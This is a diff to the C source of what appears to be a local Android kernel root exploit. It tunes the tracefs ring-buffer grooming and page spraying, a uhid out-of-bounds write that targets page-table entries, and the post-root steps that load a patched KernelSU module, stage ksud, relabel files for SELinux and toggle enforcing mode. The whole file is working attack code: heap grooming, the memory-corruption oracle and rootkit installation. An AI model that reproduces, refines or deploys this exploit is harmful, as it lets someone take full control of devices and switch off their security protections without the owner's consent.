@@ -34,8 +34,20 @@
  * Env: NOLOAD=1 skips the gate; GATE_INIT_ONLY=1 runs kopatch+init_module and
  * stops; ORACLE_ONLY=1 stops after oracle/rotation; UNNUM_BUNDLE overrides the
  * bundle directory.
+ *
+ * Gate latency optimizations (2026-12-30):
+ *  - kopatch uses minimal syms_min.txt (242 manager.ko symbols, identical KO);
+ *  - skip 5.4MB ksud copy when /data/adb/ksud already has the bundle size;
+ *  - skip `ksud install` when busybox/bootctl/resetprop already exist;
+ *  - one `.feature_config` write + `ksud feature load` instead of 4 spawns;
+ *  - skip force-stop when the manager is not running, hardcode its component
+ *    (no resolve-activity), and launch only after tracefs cleanup so app
+ *    startup load cannot stall synchronize_rcu_tasks_trace;
+ *  - oracle defaults SPRAY_N=4096, SPRAY_B=256 (env-overridable with
+ *    UNNUM_TCPU / UNNUM_SPRAY_N / UNNUM_SPRAY_B / UNNUM_RETRIES).
  */
 #define _GNU_SOURCE
+#include <dirent.h>
 #include <errno.h>
 #include <fcntl.h>
 #include <pthread.h>
@@ -70,8 +82,8 @@
 #ifndef TCPU
 #define TCPU        6
 #endif
-#define SPRAY_N     2048
-#define SPRAY_B     64
+#define SPRAY_N     4096
+#define SPRAY_B     256
 #define GROW_KB     11
 #define ORACLE_T    4044
 #define WRITE_T     4048
@@ -115,6 +127,10 @@
 
 static int g_fail = 0;
 static int g_reexec = 0;
+static int g_tcpu = TCPU;
+static int g_spray_n = SPRAY_N;
+static int g_spray_b = SPRAY_B;
+static int g_oracle_retries = 12;
 static int g_pid = 0;
 static uint8_t *g_pool = NULL;
 static size_t g_pool_off = 0, g_pool_sz = 0;
@@ -373,7 +389,7 @@ static uint64_t parse_kmalloc(const uint8_t *raw, size_t len) {
 /* ---------------- oracle / round ---------------- */
 static char g_tbuf[65536];
 static int read_trace_pipe(void) {
-    char path[128]; snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe", TCPU);
+    char path[128]; snprintf(path, sizeof(path), TR "/per_cpu/cpu%d/trace_pipe", g_tcpu);
     int fd = open(path, O_RDONLY | O_NONBLOCK);
     if (fd < 0) return -1;
     int total = 0;
@@ -408,7 +424,7 @@ static int set_oracle_payload(void) {
  * mismatch (no rotation), -1 error. *is_sig set on completed probe. */
 static int do_probe(int target, int *is_sig) {
     if (is_sig) *is_sig = 0;
-    pin_cpu(TCPU);
+    pin_cpu(g_tcpu);
     if (set_oracle_payload() != 0) return -1;
     reset_cpu7();
     ts(1);
@@ -457,7 +473,7 @@ static void pack_ptes(const uint64_t V[16], uint64_t q[16]) {
 /* OOB write round at ring-list index target (1).  returns 0 exact (+1/+28),
  * 1 no event (post==pre), 2 ambiguous, -1 pre mismatch/error. */
 static int do_round(int target, const uint64_t q[16]) {
-    pin_cpu(TCPU);
+    pin_cpu(g_tcpu);
     if (uhid_write_payload(q, 128) != 0) return -1;
     reset_cpu7();
     ts(1);
@@ -481,17 +497,22 @@ static int do_round(int target, const uint64_t q[16]) {
 
 /* ---------------- cleanup (root child) ---------------- */
 static void cleanup_tracefs(int orig_kb) {
+    int ct = getenv("CLEANUP_TIMING") != NULL;
+    long long ct0 = now_us();
     /* 1. remove hist via O_TRUNC (unreg_all: one sync) */
     { int fd = open(TRIG, O_WRONLY | O_TRUNC); if (fd >= 0) close(fd); }
+    if (ct) { long long n = now_us(); logmsg("CLEANUP step1_hist=%lldus", n - ct0); ct0 = n; }
     /* 2. remove enable_event triggers (sm_ref -> 0) */
     int re1 = write_append(TRIG, "!enable_event:synthetic:ev");
     int re2 = write_append(TRIG, "!enable_event:kmem:kmalloc");
+    if (ct) { long long n = now_us(); logmsg("CLEANUP step2_triggers=%lldus", n - ct0); ct0 = n; }
     /* 3. with sm_ref == 0 no trigger can re-enable the target events any more,
      *    so writing "0" to their enable file unregisters them if the trigger
      *    removal left them ENABLED (SOFT_DISABLED had been cleared by a
      *    background rss_stat event during the window above).  Race-free. */
     int ed = (write_plain(TR "/events/synthetic/ev/enable", "0") == 0);
     int kd = (write_plain(TR "/events/kmem/kmalloc/enable", "0") == 0);
+    if (ct) { long long n = now_us(); logmsg("CLEANUP step3_enable=%lldus", n - ct0); ct0 = n; }
     /* 4. delete synth event (dance fallback if still ENABLED, e.g. as shell) */
     errno = 0;
     if (write_append(SYNTH, "!ev") != 0) {
@@ -502,6 +523,7 @@ static void cleanup_tracefs(int orig_kb) {
         (void)write_append(TRIG, "!disable_event:synthetic:ev");
         (void)write_append(SYNTH, "!ev");
     }
+    if (ct) { long long n = now_us(); logmsg("CLEANUP step4_delsynth=%lldus", n - ct0); ct0 = n; }
     /* 5. kmalloc event must be disabled again */
     {
         char eb[16];
@@ -514,11 +536,13 @@ static void cleanup_tracefs(int orig_kb) {
     }
     /* 5b. restore kmalloc enable if it was on before the chain */
     if (g_kmalloc_was) (void)write_plain(TR "/events/kmem/kmalloc/enable", "1");
+    if (ct) { long long n = now_us(); logmsg("CLEANUP step5_kmalloc=%lldus", n - ct0); ct0 = n; }
     /* 6. restore ring size + reset + error_log */
     char b[32]; snprintf(b, sizeof(b), "%d", orig_kb);
     (void)write_plain(TR "/buffer_size_kb", b);
     reset_trace_all();
     { int fd = open(TR "/error_log", O_WRONLY | O_TRUNC); if (fd >= 0) close(fd); }
+    if (ct) { long long n = now_us(); logmsg("CLEANUP step6_bufreset=%lldus", n - ct0); }
 }
 
 /* ---------------- f171 post-root: kopatch + init_module + ksuhook + ksud ---------------- */
@@ -561,7 +585,8 @@ static int module_live(const char *name) {
 static int run_kopatch_f171(uint64_t slide, const char *bundle) {
     char ko[320], sym[320], kop[320], out[320], rel[128], slidestr[32];
     snprintf(ko, sizeof(ko), "%s/manager.ko", bundle);
-    snprintf(sym, sizeof(sym), "%s/syms.txt", bundle);
+    snprintf(sym, sizeof(sym), "%s/syms_min.txt", bundle);
+    if (access(sym, R_OK) != 0) snprintf(sym, sizeof(sym), "%s/syms.txt", bundle);
     snprintf(kop, sizeof(kop), "%s/kopatch", bundle);
     snprintf(out, sizeof(out), "%s", GATE_MODULE_PATCHED);
     char rb[256] = {0};
@@ -649,8 +674,16 @@ static int stage_ksud_f171(const char *src) {
     (void)mkdir("/data/adb/ksu", 0700);
     (void)mkdir("/data/adb/ksu/bin", 0700);
     (void)mkdir("/data/adb/modules", 0700);
-    int rc = copy_file_mode(src, "/data/adb/ksud", 0755);
-    if (rc != 0) { logmsg("GATE stage ksud FAIL rc=%d errno=%d", rc, errno); return rc; }
+    struct stat ss, ds;
+    int need_copy = 1;
+    if (stat(src, &ss) == 0 && ss.st_size > 0 &&
+        stat("/data/adb/ksud", &ds) == 0 && ds.st_size == ss.st_size)
+        need_copy = 0;
+    int rc = 0;
+    if (need_copy) {
+        rc = copy_file_mode(src, "/data/adb/ksud", 0755);
+        if (rc != 0) { logmsg("GATE stage ksud FAIL rc=%d errno=%d", rc, errno); return rc; }
+    }
     (void)unlink("/data/adb/ksu/bin/ksud");
     (void)unlink("/data/adb/ksu/bin/su");
     (void)symlink("/data/adb/ksud", "/data/adb/ksu/bin/ksud");
@@ -658,8 +691,140 @@ static int stage_ksud_f171(const char *src) {
     static const char label[] = "u:object_r:ksu_file:s0";
     errno = 0;
     int lr = lsetxattr("/data/adb/ksud", "security.selinux", label, sizeof(label), 0);
-    logmsg("GATE stage ksud ok label_rc=%d errno=%d", lr, errno);
+    logmsg("GATE stage ksud ok copy=%d label_rc=%d errno=%d", need_copy, lr, errno);
     return 0;
+}
+static int put_le32(uint8_t *p, uint32_t v) {
+    p[0] = (uint8_t)v; p[1] = (uint8_t)(v >> 8); p[2] = (uint8_t)(v >> 16); p[3] = (uint8_t)(v >> 24);
+    return 4;
+}
+static uint32_t get_le32(const uint8_t *p) {
+    return (uint32_t)p[0] | ((uint32_t)p[1] << 8) | ((uint32_t)p[2] << 16) | ((uint32_t)p[3] << 24);
+}
+static int put_le64(uint8_t *p, uint64_t v) {
+    put_le32(p, (uint32_t)v); put_le32(p + 4, (uint32_t)(v >> 32)); return 8;
+}
+static uint64_t get_le64(const uint8_t *p) {
+    return (uint64_t)get_le32(p) | ((uint64_t)get_le32(p + 4) << 32);
+}
+/* Write .feature_config (magic/version/count + id u32 + value u64 entries) so
+ * one `ksud feature load` applies all features instead of four process spawns.
+ * Preserve sulog/shell_su_adb_only from an existing config; force the four
+ * features our gate has always set. */
+static int write_feature_config_f171(void) {
+    static const uint32_t ids[6] = { 0, 1, 2, 3, 4, 6 };
+    uint64_t vals[6] = { 0, 0, 0, 0, 0, 0 };
+    static const char path[] = "/data/adb/ksu/.feature_config";
+    int fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd >= 0) {
+        uint8_t old[256];
+        ssize_t rn = read(fd, old, sizeof(old));
+        close(fd);
+        if (rn >= 12 && get_le32(old) == 0x7f4b5355u && get_le32(old + 4) == 1u) {
+            uint32_t cnt = get_le32(old + 8);
+            if (cnt <= 16 && rn >= (ssize_t)(12 + cnt * 12)) {
+                for (uint32_t i = 0; i < cnt; i++) {
+                    uint32_t id = get_le32(old + 12 + i * 12);
+                    uint64_t v = get_le64(old + 12 + i * 12 + 4);
+                    for (int k = 0; k < 6; k++) if (ids[k] == id) vals[k] = v;
+                }
+            }
+        }
+    }
+    vals[0] = 1; /* su_compat */
+    vals[1] = 1; /* kernel_umount */
+    vals[3] = 0; /* adb_root */
+    vals[4] = 0; /* selinux_hide */
+    uint8_t out[12 + 6 * 12];
+    put_le32(out, 0x7f4b5355u);
+    put_le32(out + 4, 1u);
+    put_le32(out + 8, 6u);
+    for (int i = 0; i < 6; i++) {
+        put_le32(out + 12 + i * 12, ids[i]);
+        put_le64(out + 12 + i * 12 + 4, vals[i]);
+    }
+    (void)mkdir("/data/adb/ksu", 0700);
+    fd = open(path, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0600);
+    if (fd < 0) return -1;
+    ssize_t wn = write(fd, out, sizeof(out));
+    close(fd);
+    return wn == (ssize_t)sizeof(out) ? 0 : -1;
+}
+static int proc_find_pkg(const char *pkg) {
+    DIR *d = opendir("/proc");
+    if (!d) return 0;
+    size_t pl = strlen(pkg);
+    int found = 0;
+    struct dirent *de;
+    while ((de = readdir(d))) {
+        if (de->d_name[0] < '0' || de->d_name[0] > '9') continue;
+        char p[64];
+        snprintf(p, sizeof(p), "/proc/%s/cmdline", de->d_name);
+        int fd = open(p, O_RDONLY | O_CLOEXEC);
+        if (fd < 0) continue;
+        char b[256];
+        ssize_t n = read(fd, b, sizeof(b) - 1);
+        close(fd);
+        if (n <= 0) continue;
+        b[n] = 0;
+        size_t l = strlen(b);
+        if (l == pl && !strncmp(b, pkg, pl)) { found = atoi(de->d_name); break; }
+        if (l > pl && !strncmp(b, pkg, pl) && b[pl] == ':') found = atoi(de->d_name);
+    }
+    closedir(d);
+    return found;
+}
+static void child_log_to(const char *name) {
+    char p[320];
+    snprintf(p, sizeof(p), GATE_DIR "/%s", name);
+    int lf = open(p, O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0600);
+    if (lf >= 0) { dup2(lf, 1); dup2(lf, 2); if (lf > 2) close(lf); }
+}
+static int gate_wait(pid_t p, const char *what) {
+    if (p <= 0) return -1;
+    int st = 0;
+    while (waitpid(p, &st, 0) < 0 && errno == EINTR) {}
+    int rc = WIFEXITED(st) ? WEXITSTATUS(st) : 128 + WTERMSIG(st);
+    if (rc != 0) logmsg("GATE %s exited rc=%d", what, rc);
+    return rc;
+}
+static int g_gate_launch_needed = 0;
+static void launch_manager_f171(void) {
+    int mgr_pid = proc_find_pkg("me.weishu.kernelsu");
+    if (mgr_pid > 0) {
+        logmsg("GATE manager running pid=%d -> force-stop", mgr_pid);
+        pid_t ps = fork();
+        if (ps == 0) {
+            (void)child_log_to("ksu-force-stop.log");
+            execl("/system/bin/cmd", "cmd", "activity", "force-stop",
+                  "me.weishu.kernelsu", (char *)NULL);
+            _exit(127);
+        }
+        (void)gate_wait(ps, "force-stop");
+    } else {
+        logmsg("GATE manager not running -> skip force-stop");
+    }
+    pid_t pl = fork();
+    if (pl == 0) {
+        (void)child_log_to("ksu-launch.log");
+        execl("/system/bin/cmd", "cmd", "activity", "start-activity", "-n",
+              "me.weishu.kernelsu/.ui.MainActivity", (char *)NULL);
+        _exit(127);
+    }
+    if (pl > 0) {
+        int lrc = gate_wait(pl, "launch");
+        if (lrc != 0) {
+            logmsg("GATE direct launch failed -> monkey fallback");
+            pid_t pm = fork();
+            if (pm == 0) {
+                (void)child_log_to("ksu-monkey.log");
+                execl("/system/bin/monkey", "monkey", "-p", "me.weishu.kernelsu",
+                      "-c", "android.intent.category.LAUNCHER", "1", (char *)NULL);
+                _exit(127);
+            }
+            (void)gate_wait(pm, "monkey");
+        }
+    }
 }
 static int gate_load_kernelsu_f171(uint64_t slide, const char *bundle,
                                    volatile uint8_t *enforce_byte) {
@@ -694,49 +859,49 @@ static int gate_load_kernelsu_f171(uint64_t slide, const char *bundle,
     snprintf(ksudsrc, sizeof(ksudsrc), "%s/ksud", bundle);
     int staged = (stage_ksud_f171(ksudsrc) == 0);
     if (staged) {
-        pid_t pi = fork();
-        if (pi == 0) {
-            int lf = open(GATE_DIR "/ksu-install.log", O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0600);
-            if (lf >= 0) { dup2(lf, 1); dup2(lf, 2); if (lf > 2) close(lf); }
-            char *av[] = { (char *)"ksud", (char *)"install", NULL };
+        int cfgrc = write_feature_config_f171();
+        logmsg("GATE feature_config write rc=%d", cfgrc);
+        int need_install = (access("/data/adb/ksu/bin/busybox", X_OK) != 0 ||
+                            access("/data/adb/ksu/bin/bootctl", X_OK) != 0 ||
+                            access("/data/adb/ksu/bin/resetprop", F_OK) != 0);
+        pid_t pi = -1;
+        if (need_install) {
+            pi = fork();
+            if (pi == 0) {
+                (void)child_log_to("ksu-install.log");
+                char *av[] = { (char *)"ksud", (char *)"install", NULL };
+                execv("/data/adb/ksud", av);
+                _exit(127);
+            }
+        } else {
+            logmsg("GATE skip ksud install (already installed)");
+        }
+        pid_t pf = fork();
+        if (pf == 0) {
+            (void)child_log_to("ksu-features.log");
+            char *av[] = { (char *)"ksud", (char *)"feature", (char *)"load", NULL };
             execv("/data/adb/ksud", av);
             _exit(127);
         }
-        char fcmd[1200];
-        snprintf(fcmd, sizeof(fcmd),
-                 "PATH=/system/bin:/system/xbin:/system_ext/bin; "
-                 "%s/ksud feature set su_compat 1; "
-                 "%s/ksud feature set kernel_umount 1; "
-                 "%s/ksud feature set selinux_hide 0; "
-                 "%s/ksud feature set adb_root 0",
-                 bundle, bundle, bundle, bundle);
-        pid_t pf = fork();
-        if (pf == 0) {
-            int lf = open(GATE_DIR "/ksu-features.log", O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0600);
-            if (lf >= 0) { dup2(lf, 1); dup2(lf, 2); if (lf > 2) close(lf); }
-            execl("/system/bin/sh", "sh", "-c", fcmd, (char *)NULL);
-            _exit(127);
+        int pf_rc = gate_wait(pf, "feature-load");
+        if (pf_rc != 0) {
+            logmsg("GATE feature load failed rc=%d -> fallback feature set", pf_rc);
+            pid_t pfb = fork();
+            if (pfb == 0) {
+                (void)child_log_to("ksu-features.log");
+                execl("/system/bin/sh", "sh", "-c",
+                      "PATH=/system/bin:/system/xbin:/system_ext/bin; "
+                      "/data/adb/ksud feature set su_compat 1; "
+                      "/data/adb/ksud feature set kernel_umount 1; "
+                      "/data/adb/ksud feature set selinux_hide 0; "
+                      "/data/adb/ksud feature set adb_root 0",
+                      (char *)NULL);
+                _exit(127);
+            }
+            (void)gate_wait(pfb, "feature-fallback");
         }
-        int stt;
-        if (pi > 0) while (waitpid(pi, &stt, 0) < 0 && errno == EINTR) {}
-        if (pf > 0) while (waitpid(pf, &stt, 0) < 0 && errno == EINTR) {}
-        const char *lcmd =
-            "PATH=/system/bin:/system/xbin:/system_ext/bin; "
-            "cmd activity force-stop me.weishu.kernelsu 2>/dev/null; "
-            "COMP=$(cmd package resolve-activity --brief -a android.intent.action.MAIN "
-            "-c android.intent.category.LAUNCHER -p me.weishu.kernelsu 2>/dev/null | tail -1); "
-            "case \"$COMP\" in "
-            "me.weishu.kernelsu/*) cmd activity start-activity -n \"$COMP\" >/dev/null 2>&1;; "
-            "*) monkey -p me.weishu.kernelsu -c android.intent.category.LAUNCHER 1 >/dev/null 2>&1;; "
-            "esac";
-        pid_t pl = fork();
-        if (pl == 0) {
-            int lf = open(GATE_DIR "/ksu-launch.log", O_WRONLY | O_CREAT | O_TRUNC | O_CLOEXEC, 0600);
-            if (lf >= 0) { dup2(lf, 1); dup2(lf, 2); if (lf > 2) close(lf); }
-            execl("/system/bin/sh", "sh", "-c", lcmd, (char *)NULL);
-            _exit(127);
-        }
-        if (pl > 0) while (waitpid(pl, &stt, 0) < 0 && errno == EINTR) {}
+        if (pi > 0) (void)gate_wait(pi, "install");
+        g_gate_launch_needed = 1;
     }
     logmsg("GATE stage done: kernelsu=%d ksuhook=%d ksud=%d", module_live("kernelsu"), module_live("ksuhook"), staged);
     return 0;
@@ -760,8 +925,14 @@ int main(int argc, char **argv) {
     {
         const char *re = getenv("UNNUM_REEXEC");
         if (re) g_reexec = atoi(re);
+        const char *e;
+        if ((e = getenv("UNNUM_TCPU"))) { int v = atoi(e); if (v >= 0 && v < 8) g_tcpu = v; }
+        if ((e = getenv("UNNUM_SPRAY_N"))) { int v = atoi(e); if (v >= 64 && v <= 16384) g_spray_n = v; }
+        if ((e = getenv("UNNUM_SPRAY_B"))) { int v = atoi(e); if (v >= 1 && v <= 4096) g_spray_b = v; }
+        if ((e = getenv("UNNUM_RETRIES"))) { int v = atoi(e); if (v >= 1 && v <= 12) g_oracle_retries = v; }
     }
-    logmsg("fast769c start tid=%d uid=%d reexec=%d", g_pid, (int)getuid(), g_reexec);
+    logmsg("fast769c start tid=%d uid=%d reexec=%d cpu=%d n=%d b=%d retries=%d",
+           g_pid, (int)getuid(), g_reexec, g_tcpu, g_spray_n, g_spray_b, g_oracle_retries);
 
     /* precheck */
     {
@@ -779,9 +950,9 @@ int main(int argc, char **argv) {
         if (read_file(TR "/events/kmem/kmalloc/enable", b, sizeof(b)) > 0) g_kmalloc_was = atoi(b) != 0;
         logmsg("PRECHECK ok buffer=%d kmalloc_was=%d", g_orig_buf_kb, g_kmalloc_was);
     }
-    if (pin_cpu(TCPU) != 0) { logmsg("ABORT pin"); return 2; }
-    snprintf(g_cpu_trace, sizeof(g_cpu_trace), TR "/per_cpu/cpu%d/trace", TCPU);
-    snprintf(g_stats_path, sizeof(g_stats_path), TR "/per_cpu/cpu%d/stats", TCPU);
+    if (pin_cpu(g_tcpu) != 0) { logmsg("ABORT pin"); return 2; }
+    snprintf(g_cpu_trace, sizeof(g_cpu_trace), TR "/per_cpu/cpu%d/trace", g_tcpu);
+    snprintf(g_stats_path, sizeof(g_stats_path), TR "/per_cpu/cpu%d/stats", g_tcpu);
     g_pool_sz = 16 << 20;
     g_pool = mmap(NULL, g_pool_sz, PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
     if (g_pool == MAP_FAILED) { logmsg("ABORT pool"); return 2; }
@@ -809,7 +980,7 @@ int main(int argc, char **argv) {
     ts(0);
     if (g_uhid_fd < 0) return abort_cleanup("open uhid", 3);
     {
-        char p[128]; snprintf(p, sizeof(p), TR "/per_cpu/cpu%d/trace_pipe_raw", TCPU);
+        char p[128]; snprintf(p, sizeof(p), TR "/per_cpu/cpu%d/trace_pipe_raw", g_tcpu);
         int rfd = open(p, O_RDONLY | O_NONBLOCK);
         uint8_t rb[8192];
         ssize_t n = rfd >= 0 ? read(rfd, rb, sizeof(rb)) : -1;
@@ -843,7 +1014,7 @@ int main(int argc, char **argv) {
     /* grooming: shrink 1410->7, parallel spray 2048 x 8, grow 7->11, spray_b 64 */
     if (write_plain(TR "/buffer_size_kb", "7") != 0) return abort_cleanup("shrink", 4);
     tmark("shrink");
-    if (spray_all_parallel(SPRAY_N, 0xff) != 0) return abort_cleanup("spray", 4);
+    if (spray_all_parallel(g_spray_n, 0xff) != 0) return abort_cleanup("spray", 4);
     tmark("spray_parallel");
     {
         char sb[2048]; int sn = read_file("/proc/self/status", sb, sizeof(sb));
@@ -853,22 +1024,22 @@ int main(int argc, char **argv) {
                    p1 ? p1 : "?", p2 ? p2 : "?");
         }
     }
-    pin_cpu(TCPU);
+    pin_cpu(g_tcpu);
     if (write_plain(TR "/buffer_size_kb", "11") != 0) return abort_cleanup("grow", 4);
-    if (spray_one_cpu(TCPU, SPRAY_B) != 0) return abort_cleanup("spray_b", 4);
+    if (spray_one_cpu(g_tcpu, g_spray_b) != 0) return abort_cleanup("spray_b", 4);
     tmark("grow_sprayb");
 
     /* oracle: probe until HIT (cycle 4), retry shrink+grow+spray_b up to 12 */
     int hit = 0;
-    for (int att = 0; att < 12 && !hit; att++) {
+    for (int att = 0; att < g_oracle_retries && !hit; att++) {
         if (att > 0) {
-            pin_cpu(TCPU);
+            pin_cpu(g_tcpu);
             write_plain(TR "/buffer_size_kb", "7");
             /* consume freed ring pages as PTE pages before grow, then spray
              * again after grow so the new ring page's PCP neighbours are PTE */
-            (void)spray_one_cpu(TCPU, SPRAY_B);
+            (void)spray_one_cpu(g_tcpu, g_spray_b);
             write_plain(TR "/buffer_size_kb", "11");
-            (void)spray_one_cpu(TCPU, SPRAY_B);
+            (void)spray_one_cpu(g_tcpu, g_spray_b);
             logmsg("oracle retry attempt=%d", att);
         }
         for (int probe = 0; probe < 4; probe++) {
@@ -1115,6 +1286,9 @@ int main(int argc, char **argv) {
     tmark("repair");
     cleanup_tracefs(g_orig_buf_kb);
     tmark("cleanup_done");
+    /* Launch the manager after tracefs cleanup so app startup load cannot
+     * stall synchronize_rcu_tasks_trace in cleanup; still permissive here. */
+    if (g_gate_launch_needed) launch_manager_f171();
 
     /* restore enforcing=1 via sysfs (permissive window / ksu root) */
     {
